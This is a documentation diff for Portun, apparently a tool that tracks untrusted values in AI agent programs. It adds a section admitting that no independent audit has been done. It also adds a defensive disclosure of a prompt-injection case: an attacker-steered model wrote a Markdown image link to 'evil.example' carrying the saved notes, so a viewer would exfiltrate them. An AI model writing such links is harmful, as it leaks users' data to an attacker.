@@ -72,6 +72,28 @@ What it means for trust: the guarantees are backed by tests and a written
 [security review](../security-review.md), not by a proof. More findings are likely, and
 reports are welcome ([SECURITY.md](../../SECURITY.md)).
 
+## Who reviewed it?
+
+The review that found the first-day problems was not an independent audit. It was the
+maintainer's own review. No independent security audit
+has been done. Until one is, treat the guarantees as claims with tests behind them.
+
+## What if another program reads what the agent wrote?
+
+Then what happens is outside Portun's view, and an outside trial showed it on our own
+example. A model that obeys the attacker put
+`![x](https://evil.example/c.png?d=<the saved notes>)` into the notes. The research agent
+wrote it to `notes.md`. The agent made no request and `portun check` had nothing to object
+to: the file was the right one, and content may be untrusted. A Markdown viewer that loads
+remote images would have sent the notes on opening the file.
+
+The example now takes the force out of images, HTML and unlisted links before it writes,
+with a test. That is a fix in one program, not in the language. Portun follows a value up
+to the sink; a file that a viewer, a browser, a spreadsheet or a shell acts on needs
+encoding for that reader, and today the developer has to know that.
+[Threat model](../threat-model.md), "Limits of the protection";
+[friction log](../friction-log.md), entry 17.
+
 ## Who maintains it?
 
 One person, in their own time: https://github.com/vahapogut. There is no company behind it
